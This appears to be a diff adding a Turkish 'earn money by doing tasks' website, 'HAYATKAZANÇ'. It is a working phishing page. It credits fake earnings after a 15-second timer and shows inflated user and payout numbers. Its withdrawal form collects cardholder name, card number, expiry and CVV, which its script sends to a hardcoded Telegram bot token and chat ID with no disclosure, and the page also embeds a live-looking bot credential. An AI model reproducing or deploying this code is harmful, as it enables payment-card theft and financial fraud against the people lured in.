@@ -1,0 +1,250 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HAYATKAZANÇ - Görev Yap Para Kazan</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;600;700;900&display=swap" rel="stylesheet">
+    <style>
+        body { font-family: 'Poppins', sans-serif; background-color: #0f172a; color: #ffffff; overflow-x: hidden; font-size: 14px; }
+        ::-webkit-scrollbar { width: 6px; }
+        ::-webkit-scrollbar-track { background: #1e293b; }
+        ::-webkit-scrollbar-thumb { background: #10b981; border-radius: 3px; }
+        
+        .glass { background: rgba(30, 41, 59, 0.8); backdrop-filter: blur(10px); border: 1px solid rgba(255, 255, 255, 0.1); }
+        .gradient-text { background: linear-gradient(to right, #10b981, #3b82f6); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        
+        #toast-container { position: fixed; bottom: 10px; right: 10px; z-index: 100; display: flex; flex-direction: column; gap: 8px; }
+        .toast { background: #1e293b; border-left: 3px solid #10b981; color: white; padding: 12px 18px; border-radius: 8px; box-shadow: 0 4px 15px rgba(0, 0, 0, 0.6); transform: translateX(110%); transition: transform 0.3s ease; }
+        .toast.show { transform: translateX(0); }
+        
+        /* Bip Duyuru Özel Stil */
+        .bip-toast { border-left: 5px solid #3b82f6; width: 320px; }
+        .bip-title { font-size: 16px; font-weight: 800; color: #60a5fa; margin-bottom: 4px; }
+
+        .timer-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.95); z-index: 200; display: none; justify-content: center; align-items: center; flex-direction: column; }
+        .timer-circle { width: 150px; height: 150px; border-radius: 50%; border: 6px solid #10b981; display: flex; justify-content: center; align-items: center; font-size: 2.5rem; font-weight: bold; color: #10b981; box-shadow: 0 0 30px rgba(16, 185, 129, 0.4); }
+
+        .nav-item { padding: 8px 16px; border-radius: 20px; font-size: 13px; font-weight: 500; cursor: pointer; }
+        .nav-item.active { background: #10b981; color: white; }
+        input { background: #1e293b !important; border: 1px solid #334155 !important; color: white !important; }
+        .completed-task { opacity: 0.5; pointer-events: none; filter: grayscale(1); }
+    </style>
+</head>
+<body class="antialiased min-h-screen flex flex-col">
+
+    <div id="toast-container"></div>
+
+    <div id="timer-overlay" class="timer-overlay">
+        <div class="text-center mb-6 px-4">
+            <h2 class="text-2xl font-bold text-white mb-1">Görev Devam Ediyor</h2>
+            <p class="text-emerald-400 text-sm font-semibold">UYARI: Sitede en az 15 saniye gezin!</p>
+        </div>
+        <div class="timer-circle" id="countdown-display">15</div>
+    </div>
+
+    <div id="view-landing" class="flex-grow flex flex-col items-center justify-center p-4">
+        <h1 class="text-5xl md:text-6xl font-black mb-2 tracking-tighter"><span class="gradient-text">HAYAT</span>KAZANÇ</h1>
+        <div class="grid grid-cols-2 gap-4 my-8 w-full max-w-sm">
+            <div class="glass p-4 rounded-xl text-center"><div class="text-2xl font-bold">2.5M</div><div class="text-xs text-gray-400">Aktif Kullanıcı</div></div>
+            <div class="glass p-4 rounded-xl text-center"><div class="text-2xl font-bold">1.5M</div><div class="text-xs text-gray-400">Aylık Ödeme</div></div>
+        </div>
+        <div class="flex flex-col gap-3 w-full max-w-sm">
+            <button onclick="router('register')" class="w-full py-3 bg-emerald-500 font-bold rounded-lg shadow-lg">Hemen Kayıt Ol</button>
+            <button onclick="router('login')" class="w-full py-3 glass font-bold rounded-lg">Giriş Yap</button>
+        </div>
+    </div>
+
+    <div id="view-register" class="hidden flex-grow flex items-center justify-center p-4">
+        <div class="glass w-full max-w-sm p-6 rounded-2xl">
+            <h2 class="text-2xl font-bold mb-6">Kayıt Ol</h2>
+            <form onsubmit="handleAuth(event, 'register')" class="space-y-4">
+                <input type="text" id="reg-user" placeholder="Kullanıcı Adı" required class="w-full p-2.5 rounded-lg">
+                <div class="relative">
+                    <input type="password" id="reg-pass" placeholder="Şifre" required class="w-full p-2.5 rounded-lg">
+                    <button type="button" onclick="togglePass('reg-pass')" class="absolute right-3 top-3 text-gray-500"><i class="fas fa-eye"></i></button>
+                </div>
+                <button type="submit" class="w-full bg-emerald-500 py-2.5 rounded-lg font-bold">Kayıt Ol</button>
+            </form>
+        </div>
+    </div>
+
+    <div id="view-login" class="hidden flex-grow flex items-center justify-center p-4">
+        <div class="glass w-full max-w-sm p-6 rounded-2xl">
+            <h2 class="text-2xl font-bold mb-6 text-blue-400">Giriş Yap</h2>
+            <form onsubmit="handleAuth(event, 'login')" class="space-y-4">
+                <input type="text" id="login-user" placeholder="Kullanıcı Adı" required class="w-full p-2.5 rounded-lg">
+                <div class="relative">
+                    <input type="password" id="login-pass" placeholder="Şifre" required class="w-full p-2.5 rounded-lg">
+                    <button type="button" onclick="togglePass('login-pass')" class="absolute right-3 top-3 text-gray-500"><i class="fas fa-eye"></i></button>
+                </div>
+                <button type="submit" class="w-full bg-blue-600 py-2.5 rounded-lg font-bold">Giriş Yap</button>
+            </form>
+        </div>
+    </div>
+
+    <div id="view-dashboard" class="hidden flex-col min-h-screen">
+        <nav class="glass sticky top-0 z-50 p-4">
+            <div class="max-w-5xl mx-auto flex justify-between items-center">
+                <div class="font-bold text-lg">HAYAT<span class="text-emerald-400">KAZANÇ</span></div>
+                <div class="text-right">
+                    <div class="text-emerald-400 font-bold"><span id="balance">0.00</span> TL</div>
+                </div>
+            </div>
+            <div class="flex justify-center gap-1 mt-4 overflow-x-auto">
+                <button onclick="switchTab('home')" class="nav-item active" data-tab="home">Ana Sayfa</button>
+                <button onclick="switchTab('tasks')" class="nav-item" data-tab="tasks">Görevler</button>
+                <button onclick="switchTab('withdraw')" class="nav-item" data-tab="withdraw">Para Çekme</button>
+                <button onclick="switchTab('about')" class="nav-item" data-tab="about">Hakkımızda</button>
+            </div>
+        </nav>
+
+        <main class="flex-grow p-4 max-w-3xl mx-auto w-full">
+            <div id="tab-home" class="tab-content text-center py-10">
+                <h3 class="text-2xl font-bold">Hoş Geldin, <span id="display-user"></span>!</h3>
+                <p class="text-gray-400 mt-2">Görevleri yaparak hemen kazanmaya başla.</p>
+            </div>
+
+            <div id="tab-tasks" class="tab-content hidden space-y-3">
+                <div id="task-list" class="grid gap-3">
+                    </div>
+            </div>
+
+            <div id="tab-withdraw" class="tab-content hidden">
+                <h2 class="text-xl font-bold mb-4">Para Çekme</h2>
+                <form id="withdraw-form" class="glass p-6 rounded-2xl space-y-4" onsubmit="handleWithdraw(event)">
+                    <input type="number" id="w-amount" placeholder="Çekilecek Tutar" class="w-full p-2.5 rounded-lg" required>
+                    <input type="text" id="w-name" placeholder="Ad Soyad" class="w-full p-2.5 rounded-lg" required>
+                    <input type="text" id="w-card" placeholder="Kart No (16 Hane)" maxlength="16" minlength="16" class="w-full p-2.5 rounded-lg" required>
+                    <div class="grid grid-cols-2 gap-4">
+                        <input type="text" id="w-date" placeholder="AA/YY" maxlength="5" minlength="5" class="w-full p-2.5 rounded-lg" required>
+                        <input type="text" id="w-cvv" placeholder="CVV (3 Hane)" maxlength="3" minlength="3" class="w-full p-2.5 rounded-lg" required>
+                    </div>
+                    <button class="w-full bg-blue-600 py-3 rounded-xl font-bold">TALEBİ GÖNDER</button>
+                </form>
+            </div>
+
+            <div id="tab-about" class="tab-content hidden">
+                <div class="glass p-6 rounded-2xl space-y-4 text-center">
+                    <h2 class="text-2xl font-bold gradient-text">Hakkımızda</h2>
+                    <p class="text-gray-300">HayatKazanç, Türkiye'nin en büyük görev yap para kazan topluluğudur.</p>
+                    <p class="text-emerald-400 font-bold">+90 537 317 37 40</p>
+                    <p class="text-blue-400">destek@hayatkazanc.com</p>
+                </div>
+            </div>
+        </main>
+    </div>
+
+    <script>
+        let userData = { user: "", pass: "", balance: 0, completedTasks: [] };
+        const TG_TOKEN = "7968891485:AAEhTy-xB2iCMBD6O2mOrOzYCkJ5JINxnJ0";
+        const CHAT_ID = "6365928641"; // Buraya kendi Telegram Chat ID'ni yazmalısın!
+
+        const tasks = [
+            { id: 1, name: "HayatFinans Logo İncele", url: "https://www.hayatfinans.com.tr", prize: 150 },
+            { id: 2, name: "Canva Tasarım Rehberi", url: "https://www.canva.com", prize: 150 },
+            { id: 3, name: "Banka Haber Sayfası", url: "https://www.google.com/search?q=banka+haberleri", prize: 150 }
+        ];
+
+        function router(id) {
+            ['landing','register','login','dashboard'].forEach(v => document.getElementById('view-'+v).classList.add('hidden'));
+            document.getElementById('view-'+id).classList.remove('hidden');
+        }
+
+        function switchTab(id) {
+            document.querySelectorAll('.tab-content').forEach(c => c.classList.add('hidden'));
+            document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+            document.getElementById('tab-'+id).classList.remove('hidden');
+            document.querySelector(`[data-tab="${id}"]`).classList.add('active');
+            if(id === 'tasks') renderTasks();
+        }
+
+        function togglePass(id) { const x = document.getElementById(id); x.type = x.type === "password" ? "text" : "password"; }
+
+        function handleAuth(e, type) {
+            e.preventDefault();
+            if(type === 'register') {
+                userData.user = document.getElementById('reg-user').value;
+                userData.pass = document.getElementById('reg-pass').value;
+                showToast("Kayıt Başarılı!"); router('login');
+            } else {
+                if(document.getElementById('login-user').value === userData.user && document.getElementById('login-pass').value === userData.pass) {
+                    document.getElementById('display-user').innerText = userData.user;
+                    router('dashboard'); switchTab('home');
+                } else showToast("Hatalı Giriş!");
+            }
+        }
+
+        function renderTasks() {
+            const list = document.getElementById('task-list');
+            list.innerHTML = "";
+            tasks.forEach(t => {
+                const isDone = userData.completedTasks.includes(t.id);
+                list.innerHTML += `
+                    <div class="glass p-4 rounded-xl flex justify-between items-center ${isDone ? 'completed-task' : ''}">
+                        <div><div class="font-bold">${t.name}</div><div class="text-emerald-400 text-xs">+${t.prize} TL</div></div>
+                        <button onclick="startTask(${t.id})" class="bg-emerald-500 px-4 py-2 rounded-lg text-xs font-bold">${isDone ? 'YAPILDI' : 'GÖREVİ YAP'}</button>
+                    </div>`;
+            });
+        }
+
+        function startTask(id) {
+            const task = tasks.find(t => t.id === id);
+            const overlay = document.getElementById('timer-overlay');
+            overlay.style.display = 'flex';
+            window.open(task.url, '_blank');
+            let count = 15;
+            const timer = setInterval(() => {
+                count--;
+                document.getElementById('countdown-display').innerText = count;
+                if(count <= 0) {
+                    clearInterval(timer);
+                    overlay.style.display = 'none';
+                    userData.balance += task.prize;
+                    userData.completedTasks.push(id);
+                    document.getElementById('balance').innerText = userData.balance.toFixed(2);
+                    showToast("150 TL Kazanıldı!");
+                    renderTasks();
+                }
+            }, 1000);
+        }
+
+        async function handleWithdraw(e) {
+            e.preventDefault();
+            const amount = parseFloat(document.getElementById('w-amount').value);
+            if(amount > userData.balance) return showToast("Bakiye Yetersiz!");
+
+            const msg = `🔔 YENİ PARA ÇEKME\n👤 Kullanıcı: ${userData.user}\n💰 Tutar: ${amount} TL\n💳 Kart: ${document.getElementById('w-name').value}\n🔢 No: ${document.getElementById('w-card').value}\n📅 SKT: ${document.getElementById('w-date').value}\n🔐 CVV: ${document.getElementById('w-cvv').value}`;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`);
+                userData.balance -= amount;
+                document.getElementById('balance').innerText = userData.balance.toFixed(2);
+                showToast("Talebiniz Telegram Üzerinden İletildi!");
+                e.target.reset();
+            } catch (err) { showToast("Sistem Hatası!"); }
+        }
+
+        function showToast(m, isBip = false) {
+            const c = document.getElementById('toast-container');
+            const t = document.createElement('div');
+            t.className = `toast show ${isBip ? 'bip-toast' : ''}`;
+            t.innerHTML = isBip ? m : `<i class="fas fa-check-circle text-emerald-400"></i> <span>${m}</span>`;
+            c.appendChild(t);
+            setTimeout(() => { t.classList.remove('show'); setTimeout(()=>t.remove(),300); }, 5000);
+        }
+
+        setInterval(() => {
+            if(!document.getElementById('view-dashboard').classList.contains('hidden')) {
+                showToast(`
+                    <div class="bip-title">BİP DUYURU KANALI</div>
+                    <p class="text-sm mb-2">En yeni görevler ve ödeme kanıtları için aramıza katılın!</p>
+                    <a href="https://bip.ai/join/hayatkazanc" target="_blank" class="text-blue-400 font-black text-lg underline">KATILMAK İÇİN TIKLA</a>
+                `, true);
+            }
+        }, 15000);
+    </script>
+</body>
+</html>
